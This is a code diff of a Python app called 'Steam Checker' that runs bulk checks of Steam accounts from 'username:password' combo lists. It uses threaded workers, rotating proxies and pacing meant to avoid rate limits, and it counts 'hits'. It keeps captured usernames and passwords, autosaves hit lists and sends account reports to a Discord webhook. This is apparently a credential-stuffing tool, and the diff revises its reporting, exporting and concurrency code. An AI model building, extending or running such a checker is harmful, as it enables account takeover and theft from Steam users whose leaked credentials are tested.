-        for chunk in iter(lambda: fh.read(65536), b""):
-            h.update(chunk)
-    return hmac.compare_digest(h.hexdigest().lower(), (expected_hex or "").strip().lower())
 
 
 # ===================== DISCORD COMPONENTS V2 (CV2) WEBHOOK ENGINE =====================
@@ -2030,24 +1515,21 @@ def send_steam_cv2_webhook(webhook_url, category, account=None, batch_stats=None
 
     acc = account if isinstance(account, dict) else {}
     pname = acc.get("persona_name", "") or "Unknown"
-    sid = acc.get("steamid64", "") or ""
-    uuid_val = (acc.get("uuid") or "").strip()
-    vis = acc.get("visibility", "") or ""
-    guard = acc.get("guard", "") or ""
-    country = acc.get("country", "") or ""
+    sid = acc.get("steamid64", "") or "—"
+    vis = acc.get("visibility", "Public") or "Public"
+    guard = acc.get("guard", "None") or "None"
+    country = acc.get("country", "Not Set") or "Not Set"
     lvl_raw = acc.get("level", -1)
-    level_str = str(lvl_raw) if isinstance(lvl_raw, int) and lvl_raw >= 0 else ""
+    level = str(lvl_raw) if isinstance(lvl_raw, int) and lvl_raw >= 0 else "N/A"
     g_cnt = acc.get("games_count", 0)
     vac_raw = acc.get("vac_bans", 0)
     vac_bans = str(vac_raw) if isinstance(vac_raw, int) and vac_raw >= 0 else "0"
     gb_raw = acc.get("game_bans", 0)
     game_bans = str(gb_raw) if isinstance(gb_raw, int) and gb_raw >= 0 else "0"
     trade_ban = acc.get("trade_ban", "No") or "No"
-    comm_status = acc.get("community_status", "Good Standing") or "Good Standing"
     limited = acc.get("limited", "No") or "No"
+    g_names = acc.get("games_names", []) if isinstance(acc.get("games_names"), list) else []
     notable = acc.get("notable_games", []) if isinstance(acc.get("notable_games"), list) else []
-    stats = acc.get("stats") if isinstance(acc.get("stats"), dict) else {}
-    cls = acc.get("classification") if isinstance(acc.get("classification"), dict) else {}
     avatar_url = acc.get("avatar") or "https://avatars.steamstatic.com/fef49e7fa7e1997310d705b2a6158ff8dc1cdfeb_full.jpg"
 
     url_key = hashlib.sha256(url.encode("utf-8")).hexdigest()[:16]
@@ -2061,10 +1543,16 @@ def send_steam_cv2_webhook(webhook_url, category, account=None, batch_stats=None
     files_to_attach = []
     file_components = []
 
-    if acc:
-        report_bytes = build_accountinfo_txt(acc).encode("utf-8")
-        files_to_attach.append(("Accountinfo.txt", report_bytes))
-        file_components.append({"type": 13, "file": {"url": "attachment://Accountinfo.txt"}})
+    if g_names:
+        games_txt = (
+            f"Steam Account: {pname} ({sid})\n"
+            f"Total Games: {g_cnt}\n"
+            + "-" * 40 + "\n"
+            + "\n".join(f"{i}. {name}" for i, name in enumerate(g_names, 1))
+            + "\n"
+        ).encode("utf-8")
+        files_to_attach.append(("games.txt", games_txt))
+        file_components.append({"type": 13, "file": {"url": "attachment://games.txt"}})
 
     children = [
         {
@@ -2073,7 +1561,7 @@ def send_steam_cv2_webhook(webhook_url, category, account=None, batch_stats=None
                 {
                     "type": 10,
                     "content": (
-                        f"### {em['title']} STEAM CHECKER • ACCOUNT REPORT\n"
+                        f"### {em['title']} STEAM CHECKER\n"
                         f"-# {pname if acc else category}"
                     ),
                 }
@@ -2087,95 +1575,64 @@ def send_steam_cv2_webhook(webhook_url, category, account=None, batch_stats=None
     ]
 
     if acc:
-        info_rows = ["**👤 ACCOUNT INFORMATION**", ""]
-        info_rows.append(f"• **Username:** `{pname}`")
-        if sid:
-            info_rows.append(f"{em['steamid']} **SteamID64:** `{sid}`")
-        if uuid_val:
-            info_rows.append(f"• **UUID:** `{uuid_val}`")
-        if vis:
-            info_rows.append(f"{em['visibility']} **Visibility:** {vis}")
-        if country:
-            info_rows.append(f"🌍 **Country:** {country}")
-        if guard and guard != "N/A":
-            info_rows.append(f"🛡️ **Steam Guard:** {guard}")
-        if level_str:
-            info_rows.append(f"⭐ **Steam Level:** {level_str}")
+        acc_info_md = (
+            f"**👤 ACCOUNT INFORMATION**\n\n"
+            f"{em['steamid']} **Steam ID:**\n`{sid}`\n\n"
+            f"📌 **Status:** {em['status_ok']} Working Account\n"
+            f"{em['visibility']} **Visibility:** {vis}\n"
+            f"🛡️ **Steam Guard:** {guard}\n"
+            f"🌍 **Country:** {country}\n"
+            f"⭐ **Steam Level:** {level}"
+        )
+        acc_stats_md = (
+            f"**📊 ACCOUNT STATISTICS**\n\n"
+            f"{em['games']} **Total Games:** {g_cnt}\n"
+            f"🚫 **VAC Bans:** {vac_bans}\n"
+            f"🔨 **Game Bans:** {game_bans}\n"
+            f"🔒 **Trade Ban:** {trade_ban}\n"
+            f"⚠️ **Limited Account:** {limited}"
+        )
         children.append({"type": 14, "divider": True, "spacing": 1})
-        children.append({"type": 10, "content": "\n".join(info_rows)})
-
-        paid_cnt = stats.get("paid_count", 0)
-        free_cnt = stats.get("free_count", 0)
-        unk_cnt = stats.get("unknown_count", 0)
-        total_pt = format_playtime(stats.get("total_playtime", 0))
-        cls_lbl = cls.get("label", "Basic")
-        cls_crit = cls.get("criteria_text", "")
-        stat_rows = [
-            "**💎 ACCOUNT STATISTICS**",
-            "",
-            f"{em['games']} **Total Games:** `{g_cnt}`",
-            f"💎 **Paid Games:** `{paid_cnt}` | 🆓 **Free:** `{free_cnt}` | ❓ **Unknown:** `{unk_cnt}`",
-            f"⏱️ **Total Playtime:** `{total_pt}`",
-            f"🏷️ **Classification:** `{cls_lbl}`" + (f" _({cls_crit})_" if cls_crit else ""),
-        ]
+        children.append({"type": 10, "content": acc_info_md})
         children.append({"type": 14, "divider": True, "spacing": 1})
-        children.append({"type": 10, "content": "\n".join(stat_rows)})
-
-        paid_list = stats.get("paid_games") or []
-        free_list = stats.get("free_games") or []
-        paid_prev = ", ".join(g["name"] for g in paid_list[:5]) + (f" (+{len(paid_list) - 5} more)" if len(paid_list) > 5 else "") if paid_list else "None verified"
-        free_prev = ", ".join(g["name"] for g in free_list[:5]) + (f" (+{len(free_list) - 5} more)" if len(free_list) > 5 else "") if free_list else "None verified"
-        split_rows = [
-            "**📊 PAID VS FREE GAMES**",
-            "",
-            f"💎 **Paid ({paid_cnt} • {format_playtime(stats.get('paid_playtime', 0))}):** {paid_prev}",
-            f"🆓 **Free ({free_cnt} • {format_playtime(stats.get('free_playtime', 0))}):** {free_prev}",
-        ]
-        if unk_cnt > 0:
-            split_rows.append(f"❓ **Unknown Pricing:** `{unk_cnt}` titles")
-        children.append({"type": 14, "divider": True, "spacing": 1})
-        children.append({"type": 10, "content": "\n".join(split_rows)})
-
-        ban_rows = [
-            "**🛡️ BAN INFORMATION**",
-            "",
-            f"🚫 **VAC Bans:** `{vac_bans}` | 🔨 **Game Bans:** `{game_bans}`",
-            f"🔒 **Trade Ban:** `{trade_ban}` | ⚖️ **Community:** `{comm_status}`",
-            f"⚠️ **Limited Account:** `{limited}`",
-        ]
-        children.append({"type": 14, "divider": True, "spacing": 1})
-        children.append({"type": 10, "content": "\n".join(ban_rows)})
+        children.append({"type": 10, "content": acc_stats_md})
 
         if notable:
             notable_lines = "\n".join(
                 f"• **{n['name']}** — `{format_playtime(n.get('playtime', 0))}`"
-                for n in notable[:8]
+                for n in notable[:10]
             )
-            children.append({"type": 14, "divider": True, "spacing": 1})
-            children.append({"type": 10, "content": f"**⭐ NOTABLE GAMES**\n\n{notable_lines}"})
+        else:
+            notable_lines = "_None detected_"
+
+        children.append({"type": 14, "divider": True, "spacing": 1})
+        children.append({
+            "type": 10,
+            "content": f"**⭐ NOTABLE GAMES**\n\n{notable_lines}",
+        })
 
     if isinstance(batch_stats, dict):
         bulk_md = (
             f"**{em['bulk']} BULK CHECK SUMMARY**\n\n"
-            f"📋 **Checked:** `{batch_stats.get('processed', 0)}`\n"
-            f"{em['status_ok']} **Working:** `{batch_stats.get('working', 0)}` | "
-            f"{em['status_bad']} **Failed:** `{batch_stats.get('failed', 0)}`\n"
-            f"{em['games']} **Total Games:** `{batch_stats.get('total_games', 0)}`"
+            f"📋 **Checked:** {batch_stats.get('processed', 0)}\n"
+            f"{em['status_ok']} **Working:** {batch_stats.get('working', 0)}\n"
+            f"{em['status_bad']} **Failed:** {batch_stats.get('failed', 0)}\n"
+            f"{em['games']} **Total Games:** {batch_stats.get('total_games', 0)}"
         )
         children.append({"type": 14, "divider": True, "spacing": 1})
         children.append({"type": 10, "content": bulk_md})
 
     if file_components:
         children.append({"type": 14, "divider": True, "spacing": 1})
-        children.append({"type": 10, "content": "**📎 ACCOUNT FILES**\n\n📄 `Accountinfo.txt`"})
+        children.append({"type": 10, "content": "**📎 ACCOUNT FILES**\n\n📄 `games.txt`"})
         children.extend(file_components)
 
     children.append({"type": 14, "divider": True, "spacing": 1})
     children.append({
         "type": 10,
         "content": (
-            f"{em['footer']} **Steam Checker v{APP_VERSION}**\n"
-            f"-# 👨‍💻 Developer: {OWNER_NAME} (`{OWNER_DISCORD_USER}`)"
+            f"{em['footer']} **STEAM CHECKER v{APP_VERSION}**\n"
+            f"-# 👨‍💻 Developer: {OWNER_NAME} • 🔹 Discord: `{OWNER_DISCORD_USER}`"
         ),
     })
 
@@ -2267,13 +1724,7 @@ def main(page: ft.Page):
         "timeout": max(5, min(60, int(raw_settings.get("timeout", 20) or 20))),
         "check_delay": max(0.0, float(raw_settings.get("check_delay", 0.6) if raw_settings.get("check_delay") is not None else 0.6)),
         "proxy_mode": raw_settings.get("proxy_mode", "direct") if raw_settings.get("proxy_mode") in ("direct", "single", "list") else "direct",
-        "level_threshold": max(1, int(raw_settings.get("level_threshold", 10) or 10)),
-        "paid_threshold": max(1, int(raw_settings.get("paid_threshold", 10) or 10)),
-        "github_repo": str(raw_settings.get("github_repo") or GITHUB_DEFAULT_REPO).strip(),
     }
-    saved_db = SavedResultsDB()
-    saved_filter = {"mode": "all"}
-    update_state = {"checking": False, "msg": "", "url": ""}
 
     saved_emojis = storage_get(STORAGE_KEY_EMOJIS, {})
     cv2_emojis = dict(DEFAULT_CV2_EMOJIS)
@@ -2285,7 +1736,6 @@ def main(page: ft.Page):
     webhook_cfg = {"url": ""}
     steam_api_cfg = {"key": ""}
     proxy_cfg = {"url": "", "list": []}
-    gh_cfg = {"token": ""}
 
     def load_encrypted_data():
         enc_wh = storage_get(STORAGE_KEY_WEBHOOK_ENC)
@@ -2306,11 +1756,6 @@ def main(page: ft.Page):
             if isinstance(dec_px, dict):
                 proxy_cfg["url"] = dec_px.get("url", "")
                 proxy_cfg["list"] = dec_px.get("list", []) if isinstance(dec_px.get("list"), list) else []
-        enc_gh = storage_get(STORAGE_KEY_GH_TOKEN_ENC)
-        if enc_gh:
-            dec_gh = decrypt_secret_json(enc_gh, sec_state["vault_key"], default={})
-            if isinstance(dec_gh, dict):
-                gh_cfg["token"] = dec_gh.get("token", "")
 
     def persist_webhook():
         storage_set(STORAGE_KEY_WEBHOOK_ENC, encrypt_secret_json({"url": webhook_cfg["url"]}, sec_state["vault_key"]))
@@ -2320,9 +1765,6 @@ def main(page: ft.Page):
 
     def persist_proxy():
         storage_set(STORAGE_KEY_PROXY_ENC, encrypt_secret_json({"url": proxy_cfg["url"], "list": proxy_cfg["list"][:500]}, sec_state["vault_key"]))
-
-    def persist_gh_token():
-        storage_set(STORAGE_KEY_GH_TOKEN_ENC, encrypt_secret_json({"token": gh_cfg["token"]}, sec_state["vault_key"]))
 
     def build_active_rotator():
         mode = app_settings.get("proxy_mode", "direct")
@@ -2381,18 +1823,22 @@ def main(page: ft.Page):
 
     bulk_state = {
         "active": False,
+        "paused": False,
         "cancel": False,
         "raw_input": "",
-        "file_entries": [],
         "file_label": "No file loaded • 1 SteamID64 / URL / Vanity / username:password per line (.txt)",
         "total": 0,
         "processed": 0,
         "working": 0,
         "failed": 0,
         "total_games": 0,
-        "status_msg": "Ready for bulk Steam check (anti-429 pacing active).",
+        "status_msg": "Ready for bulk Steam check (real-time engine + anti-429 pacing).",
         "results": [],
-        "hits": [],
+        "all_results": [],
+        "filter_mode": "all",  # all | hits | value | failed
+        "search_query": "",
+        "started_at": 0.0,
+        "last_autosave": "",
     }
 
     # ---------- Toast & Clipboard ----------
@@ -2585,7 +2031,7 @@ def main(page: ft.Page):
         )
 
     # ---------- File Pickers ----------
-    export_buf = {"text": ""}
+    export_buf = {"text": "", "filename": "hits.txt"}
 
     def on_bulk_file_picked(e: ft.FilePickerResultEvent):
         if not e.files:
@@ -2598,65 +2044,32 @@ def main(page: ft.Page):
         try:
             with open(fpath, "r", encoding="utf-8", errors="replace") as fh:
                 entries = parse_bulk_steam_inputs(fh.read())
-            bulk_state["file_entries"] = entries
-            if len(entries) > 80:
-                preview_lines = entries[:25] + [f"# ... (+{len(entries) - 25:,} more accounts loaded from {fobj.name})"]
-                bulk_state["raw_input"] = "\n".join(preview_lines)
-            else:
-                bulk_state["raw_input"] = "\n".join(entries)
-            bulk_state["file_label"] = f"Loaded: {fobj.name} ({len(entries):,} entries ready)"
+            bulk_state["raw_input"] = "\n".join(entries)
+            bulk_state["file_label"] = f"Loaded: {fobj.name} ({len(entries)} entries)"
             bulk_state["total"] = len(entries)
-            bulk_state["processed"] = 0
-            bulk_state["working"] = 0
-            bulk_state["failed"] = 0
-            bulk_state["total_games"] = 0
-            bulk_state["status_msg"] = f"Ready to check {len(entries):,} accounts from {fobj.name}."
             render_active_screen()
-            toast(f"Imported {len(entries):,} entries!", "#059669")
+            toast(f"Imported {len(entries)} entries!", "#059669")
         except Exception as err:
             toast(f"File error: {err}", "#DC2626")
 
-    def _save_export_locally(filename, text_data):
-        safe_name = re.sub(r"[^A-Za-z0-9._-]+", "_", (filename or "export.txt")).strip("._") or "export.txt"
-        candidates = [
-            "/storage/emulated/0/Download/SteamChecker",
-            "/sdcard/Download/SteamChecker",
-            os.path.join(os.path.expanduser("~"), "SteamChecker_Exports"),
-            os.path.join(os.getcwd(), "SteamChecker_Exports"),
-        ]
-        for folder in candidates:
-            try:
-                os.makedirs(folder, exist_ok=True)
-                fpath = os.path.join(folder, safe_name)
-                with open(fpath, "w", encoding="utf-8") as fh:
-                    fh.write(text_data)
-                return fpath
-            except Exception:
-                continue
-        return None
-
     def on_export_saved(e: ft.FilePickerResultEvent):
-        if not e.path:
+        fname = export_buf.get("filename") or "hits.txt"
+        data = export_buf.get("text") or ""
+        if not data:
             return
-        p = str(e.path)
-        # On Android, Flet 0.28.3 FilePicker.save_file returns SAF virtual paths like '/document/5851'
-        if p.startswith("/document/") or p.startswith("content://"):
-            saved_path = export_buf.get("last_path") or _save_export_locally(export_buf.get("filename", "export.txt"), export_buf["text"])
-            if saved_path:
-                toast(f"Saved to {saved_path} & copied!", "#059669")
-            else:
-                toast("Copied to clipboard! (Android scoped storage blocked direct file write)", "#059669")
-            return
-        try:
-            with open(p, "w", encoding="utf-8") as fh:
-                fh.write(export_buf["text"])
-            toast(f"Exported to {os.path.basename(p)}!", "#059669")
-        except Exception:
-            saved_path = export_buf.get("last_path") or _save_export_locally(export_buf.get("filename", "export.txt"), export_buf["text"])
-            if saved_path:
-                toast(f"Saved to {saved_path} & copied!", "#059669")
-            else:
-                toast("Copied to clipboard!", "#059669")
+        if e.path:
+            try:
+                with open(e.path, "w", encoding="utf-8") as fh:
+                    fh.write(data)
+                toast(f"Saved: {os.path.basename(e.path)}", "#059669")
+                return
+            except Exception:
+                pass
+        saved_path, err = save_text_to_local_fallback(fname, data)
+        if saved_path:
+            toast(f"Saved to {saved_path} (also copied!)", "#059669")
+        else:
+            toast(f"Copied to clipboard (file save unavailable: {err})", "#D97706")
 
     def on_proxy_file_picked(e: ft.FilePickerResultEvent):
         if not e.files:
@@ -2692,25 +2105,19 @@ def main(page: ft.Page):
             return
         export_buf["text"] = text_data
         export_buf["filename"] = filename
-        page.set_clipboard(text_data)
-        saved_path = _save_export_locally(filename, text_data)
-        export_buf["last_path"] = saved_path
-
-        is_mobile = page.platform in (ft.PagePlatform.ANDROID, ft.PagePlatform.IOS)
-        if is_mobile:
-            if saved_path:
-                toast(f"{label} saved to {saved_path} & copied!", "#059669")
-            else:
-                toast(f"{label} copied to clipboard!", "#059669")
-            return
-
+        try:
+            page.set_clipboard(text_data)
+        except Exception:
+            pass
+        saved_path, _ = save_text_to_local_fallback(filename, text_data)
         if saved_path:
-            toast(f"{label} copied! Choose folder to save...", "#059669")
+            toast(f"Exported {label} → {saved_path} & copied!", "#059669")
+        else:
+            toast(f"Copied {label} to clipboard!", "#059669")
         try:
             export_saver.save_file(dialog_title=f"Save {filename}", file_name=filename, allowed_extensions=["txt"])
         except Exception:
-            if saved_path:
-                toast(f"Saved to {saved_path}!", "#059669")
+            pass
 
     # ---------- Core Actions ----------
     def run_single_check(e=None):
@@ -2737,10 +2144,7 @@ def main(page: ft.Page):
                     use_cache=True,
                     proxy_url=rot.next(),
                     timeout=app_settings["timeout"],
-                    level_threshold=app_settings["level_threshold"],
-                    paid_threshold=app_settings["paid_threshold"],
                 )
-                saved_db.save_account(acc)
                 single_state["account"] = acc
                 single_state["ok"] = True
                 tag = "HIT" if acc.get("auth_mode") else "WORKING"
@@ -2766,24 +2170,14 @@ def main(page: ft.Page):
         if bulk_state["active"]:
             toast("Bulk check is already running.", "#D97706")
             return
-
-        if bulk_state.get("file_entries"):
-            entries = list(bulk_state["file_entries"])
-        else:
-            entries = parse_bulk_steam_inputs(bulk_state["raw_input"])
-            # If user pasted a huge list directly, move it to file_entries & trim TextField preview so Android doesn't freeze
-            if len(entries) > 80:
-                bulk_state["file_entries"] = entries
-                bulk_state["raw_input"] = "\n".join(
-                    entries[:25] + [f"# ... (+{len(entries) - 25:,} more accounts queued)"]
-                )
-
+        entries = parse_bulk_steam_inputs(bulk_state["raw_input"])
         if not entries:
             toast("Paste entries or import a .txt file first.", "#D97706")
             return
 
         bulk_state.update({
             "active": True,
+            "paused": False,
             "cancel": False,
             "total": len(entries),
             "processed": 0,
@@ -2791,8 +2185,10 @@ def main(page: ft.Page):
             "failed": 0,
             "total_games": 0,
             "results": [],
-            "hits": [],
-            "status_msg": f"Starting bulk check for {len(entries):,} accounts...",
+            "all_results": [],
+            "started_at": time.time(),
+            "last_autosave": "",
+            "status_msg": f"Checking 0 / {len(entries)}...",
         })
         render_shell_header()
         render_active_screen()
@@ -2803,148 +2199,153 @@ def main(page: ft.Page):
                 workers = max(1, min(16, int(app_settings.get("workers", 4) or 4)))
                 delay = max(0.0, float(app_settings.get("check_delay", 0.6) or 0.0))
                 timeout_s = int(app_settings.get("timeout", 20) or 20)
-                lvl_th = app_settings["level_threshold"]
-                paid_th = app_settings["paid_threshold"]
-                api_k = steam_api_cfg["key"]
-                px_u = proxy_cfg["url"]
+                lock = threading.Lock()
+                last_ui_ts = [0.0]
 
-                work_q = queue.Queue()
-                for idx, raw_line in enumerate(entries, 1):
-                    work_q.put((idx, raw_line))
-
-                state_lock = threading.Lock()
-                pace_lock = threading.Lock()
-                pace_state = {"next_slot": 0.0}
-                ui_state = {"last_refresh": 0.0}
-
-                def _maybe_refresh_ui(force=False):
-                    now = time.monotonic()
-                    if force or (now - ui_state["last_refresh"]) >= 0.35:
-                        ui_state["last_refresh"] = now
+                def _record_item(item):
+                    if item is None:
+                        return
+                    now_ts = time.time()
+                    should_render = False
+                    with lock:
+                        bulk_state["processed"] += 1
+                        if item["ok"]:
+                            bulk_state["working"] += 1
+                            bulk_state["total_games"] += item["games"]
+                        else:
+                            bulk_state["failed"] += 1
+                        bulk_state["all_results"].append(item)
+                        bulk_state["results"].insert(0, item)
+                        if len(bulk_state["results"]) > 300:
+                            bulk_state["results"].pop()
+                        elapsed = max(0.1, now_ts - bulk_state["started_at"])
+                        cpm = int((bulk_state["processed"] / elapsed) * 60)
+                        rem = max(0, len(entries) - bulk_state["processed"])
+                        eta_s = int(rem / (bulk_state["processed"] / elapsed)) if bulk_state["processed"] > 0 else 0
+                        eta_txt = f"{eta_s // 60}m {eta_s % 60}s" if eta_s >= 60 else f"{eta_s}s"
+                        pause_tag = " [PAUSED]" if bulk_state["paused"] else ""
+                        bulk_state["status_msg"] = (
+                            f"[{bulk_state['processed']}/{len(entries)}]{pause_tag} "
+                            f"{bulk_state['working']} hits • {bulk_state['failed']} bad • "
+                            f"{cpm} CPM • ETA {eta_txt}"
+                        )
+                        if (now_ts - last_ui_ts[0]) >= 0.18 or bulk_state["processed"] == len(entries):
+                            last_ui_ts[0] = now_ts
+                            should_render = True
+                    if should_render:
                         render_active_screen()
 
-                def _sleep_cancelable(seconds):
-                    end_t = time.monotonic() + seconds
-                    while not bulk_state["cancel"]:
-                        rem = end_t - time.monotonic()
-                        if rem <= 0:
+                def _check_one(idx, raw_line):
+                    while bulk_state["paused"] and not bulk_state["cancel"]:
+                        time.sleep(0.2)
+                    if bulk_state["cancel"]:
+                        return None
+                    combo = parse_combo_credentials(raw_line)
+                    label = combo[0] if combo else raw_line[:24]
+                    try:
+                        acc = check_steam_account(
+                            raw_line,
+                            api_key=steam_api_cfg["key"],
+                            use_cache=True,
+                            proxy_url=rot.next(),
+                            timeout=timeout_s,
+                        )
+                        g_prev = (
+                            ", ".join(acc["games_names"][:4]) + ("..." if len(acc["games_names"]) > 4 else "")
+                            if acc["games_names"]
+                            else acc["games_note"]
+                        )
+                        item = {
+                            "ok": True,
+                            "raw_input": raw_line,
+                            "has_value": bool(acc.get("has_value")),
+                            "username": acc.get("username", ""),
+                            "password": acc.get("password", ""),
+                            "name": acc["persona_name"],
+                            "sid": acc["steamid64"] or "—",
+                            "games": acc["games_count"],
+                            "games_list": acc.get("games_list", []),
+                            "names": acc["games_names"],
+                            "plan": acc.get("plan", ""),
+                            "guard": acc.get("guard", "N/A"),
+                            "preview": f"{acc.get('plan', '')} • {g_prev}" if acc.get("plan") else g_prev,
+                        }
+                    except SteamAPIError as err:
+                        item = {
+                            "ok": False,
+                            "raw_input": raw_line,
+                            "has_value": False,
+                            "username": combo[0] if combo else "",
+                            "password": combo[1] if combo else "",
+                            "name": label,
+                            "sid": "—",
+                            "games": 0,
+                            "games_list": [],
+                            "names": [],
+                            "plan": "",
+                            "guard": "—",
+                            "preview": scrub_secrets(str(err), [steam_api_cfg["key"], proxy_cfg["url"]]),
+                        }
+                    except Exception as err:
+                        item = {
+                            "ok": False,
+                            "raw_input": raw_line,
+                            "has_value": False,
+                            "username": combo[0] if combo else "",
+                            "password": combo[1] if combo else "",
+                            "name": label,
+                            "sid": "—",
+                            "games": 0,
+                            "games_list": [],
+                            "names": [],
+                            "plan": "",
+                            "guard": "—",
+                            "preview": f"Error: {scrub_secrets(str(err), [steam_api_cfg['key'], proxy_cfg['url']])}",
+                        }
+                    _record_item(item)
+                    return item
+
+                with ThreadPoolExecutor(max_workers=workers) as pool:
+                    futures = []
+                    for idx, raw_line in enumerate(entries, 1):
+                        while bulk_state["paused"] and not bulk_state["cancel"]:
+                            time.sleep(0.2)
+                        if bulk_state["cancel"]:
                             break
-                        time.sleep(min(0.1, rem))
+                        futures.append(pool.submit(_check_one, idx, raw_line))
+                        if delay > 0 and idx < len(entries):
+                            # Interruptible sleep so Stop reacts immediately
+                            slept = 0.0
+                            while slept < delay and not bulk_state["cancel"]:
+                                step = min(0.1, delay - slept)
+                                time.sleep(step)
+                                slept += step
 
-                def _worker_loop():
-                    while not bulk_state["cancel"]:
+                    for fut in as_completed(futures):
                         try:
-                            idx, raw_line = work_q.get_nowait()
-                        except queue.Empty:
-                            break
+                            fut.result()
+                        except Exception:
+                            pass
 
-                        try:
-                            # Global pacing across workers without blocking result collection
-                            if delay > 0:
-                                with pace_lock:
-                                    now_m = time.monotonic()
-                                    wait_s = max(0.0, pace_state["next_slot"] - now_m)
-                                    pace_state["next_slot"] = max(now_m, pace_state["next_slot"]) + delay
-                                if wait_s > 0:
-                                    _sleep_cancelable(wait_s)
-                                    if bulk_state["cancel"]:
-                                        break
-
-                            combo = parse_combo_credentials(raw_line)
-                            label = combo[0] if combo else raw_line[:24]
-                            try:
-                                acc = check_steam_account(
-                                    raw_line,
-                                    api_key=api_k,
-                                    use_cache=True,
-                                    proxy_url=rot.next(),
-                                    timeout=timeout_s,
-                                    level_threshold=lvl_th,
-                                    paid_threshold=paid_th,
-                                )
-                                saved_db.save_account(acc)
-                                g_prev = (
-                                    ", ".join(acc["games_names"][:4]) + ("..." if len(acc["games_names"]) > 4 else "")
-                                    if acc["games_names"]
-                                    else acc["games_note"]
-                                )
-                                item = {
-                                    "ok": True,
-                                    "has_value": bool(acc.get("has_value")),
-                                    "username": acc.get("username", ""),
-                                    "password": acc.get("password", ""),
-                                    "name": acc["persona_name"],
-                                    "sid": acc["steamid64"] or "—",
-                                    "games": acc["games_count"],
-                                    "games_list": acc.get("games_list", []),
-                                    "names": acc["games_names"],
-                                    "plan": acc.get("plan", ""),
-                                    "guard": acc.get("guard", "N/A"),
-                                    "preview": f"{acc.get('plan', '')} • {g_prev}" if acc.get("plan") else g_prev,
-                                }
-                                # Send individual Accountinfo.txt CV2 webhook for each working hit asynchronously
-                                threading.Thread(
-                                    target=lambda a=acc: dispatch_cv2_reports("Bulk Hit", account=a),
-                                    daemon=True,
-                                ).start()
-                            except Exception as err:
-                                item = {
-                                    "ok": False,
-                                    "has_value": False,
-                                    "username": combo[0] if combo else "",
-                                    "password": "",
-                                    "name": label,
-                                    "sid": "—",
-                                    "games": 0,
-                                    "games_list": [],
-                                    "names": [],
-                                    "plan": "",
-                                    "guard": "—",
-                                    "preview": scrub_secrets(str(err), [api_k, px_u]),
-                                }
-
-                            with state_lock:
-                                bulk_state["processed"] += 1
-                                if item["ok"]:
-                                    bulk_state["working"] += 1
-                                    bulk_state["total_games"] += item["games"]
-                                    bulk_state["hits"].append(item)
-                                else:
-                                    bulk_state["failed"] += 1
-                                bulk_state["results"].insert(0, item)
-                                if len(bulk_state["results"]) > 60:
-                                    bulk_state["results"].pop()
-                                bulk_state["status_msg"] = (
-                                    f"[{bulk_state['processed']:,}/{len(entries):,}] "
-                                    f"{bulk_state['working']} hits • {bulk_state['failed']} bad/err • "
-                                    f"{bulk_state['total_games']} games"
-                                )
-                                force_first = (bulk_state["processed"] == 1) or item["ok"]
-                            _maybe_refresh_ui(force=force_first)
-                        finally:
-                            work_q.task_done()
-
-                threads = [
-                    threading.Thread(target=_worker_loop, daemon=True)
-                    for _ in range(min(workers, len(entries)))
-                ]
-                for t in threads:
-                    t.start()
-                for t in threads:
-                    t.join()
+                # Auto-save clean 1-token-per-line hits backup if any hits were found
+                clean_hits = build_clean_hits_export(bulk_state["all_results"])
+                if clean_hits.strip():
+                    saved_auto, _ = save_text_to_local_fallback("autosave_hits.txt", clean_hits)
+                    if saved_auto:
+                        bulk_state["last_autosave"] = saved_auto
 
                 if bulk_state["cancel"]:
                     bulk_state["status_msg"] = (
-                        f"Stopped at {bulk_state['processed']:,} / {len(entries):,} • "
-                        f"{bulk_state['working']} hits • {bulk_state['failed']} bad/err."
+                        f"Stopped at {bulk_state['processed']}/{bulk_state['total']} • "
+                        f"{bulk_state['working']} hits • {bulk_state['failed']} failed."
                     )
-                    toast(f"Stopped at {bulk_state['processed']:,}/{len(entries):,}.", "#D97706")
+                    toast(f"Bulk stopped: {bulk_state['working']} hits captured.", "#D97706")
                 else:
                     bulk_state["status_msg"] = (
-                        f"Done! {bulk_state['working']} working • {bulk_state['failed']} failed • "
+                        f"Done! {bulk_state['working']} hits • {bulk_state['failed']} failed • "
                         f"{bulk_state['total_games']} total games."
                     )
-                    toast(f"Bulk complete: {bulk_state['working']}/{bulk_state['total']} working!", "#059669")
+                    toast(f"Bulk complete: {bulk_state['working']}/{bulk_state['total']} hits!", "#059669")
 
                 dispatch_cv2_reports(
                     "Bulk Check",
@@ -2957,6 +2358,7 @@ def main(page: ft.Page):
                 )
             finally:
                 bulk_state["active"] = False
+                bulk_state["paused"] = False
                 bulk_state["cancel"] = False
                 render_shell_header()
                 render_active_screen()
@@ -3193,91 +2595,6 @@ def main(page: ft.Page):
                 metric_children.append(ft.Text(f"Top Played: {top_str}", size=11, color=th["text_secondary"]))
             metrics_card = glass_card(ft.Column(metric_children, spacing=8), padding=14)
 
-        stats_card = ft.Container(visible=False)
-        if acc:
-            st_data = acc.get("stats") or {}
-            cls_data = acc.get("classification") or {}
-            paid_c = st_data.get("paid_count", 0)
-            free_c = st_data.get("free_count", 0)
-            unk_c = st_data.get("unknown_count", 0)
-            tot_g = max(1, paid_c + free_c + unk_c)
-            paid_ratio = paid_c / tot_g
-            paid_list = st_data.get("paid_games") or []
-            free_list = st_data.get("free_games") or []
-            unk_list = st_data.get("unknown_games") or []
-
-            def _preview_rows(items, accent_col):
-                if not items:
-                    return [ft.Text("None verified", size=11, color=th["text_muted"])]
-                out_r = []
-                for g in items[:8]:
-                    out_r.append(
-                        ft.Row(
-                            [
-                                ft.Text(g["name"], size=11, color=th["text_primary"], expand=True),
-                                ft.Text(format_playtime(g.get("playtime", 0)), size=10, color=accent_col, weight=ft.FontWeight.BOLD),
-                            ],
-                            spacing=6,
-                        )
-                    )
-                if len(items) > 8:
-                    out_r.append(ft.Text(f"+{len(items) - 8} more (see Accountinfo.txt)", size=10, color=th["text_muted"]))
-                return out_r
-
-            stats_card = glass_card(
-                ft.Column(
-                    [
-                        ft.Row(
-                            [
-                                section_label("💎 ACCOUNT STATISTICS", ICONS.ANALYTICS),
-                                badge_pill(cls_data.get("label", "Basic"), ok=True if cls_data.get("label") != "Basic" else None),
-                            ],
-                            alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
-                        ),
-                        ft.Text(cls_data.get("criteria_text", ""), size=10, color=th["text_muted"]),
-                        ft.Row(
-                            [
-                                stat_tile("PAID", str(paid_c), "#38BDF8", icon=ICONS.DIAMOND),
-                                stat_tile("FREE", str(free_c), "#10B981", icon=ICONS.CARD_GIFTCARD),
-                                stat_tile("UNKNOWN", str(unk_c), "#F59E0B", icon=ICONS.HELP_OUTLINE),
-                            ],
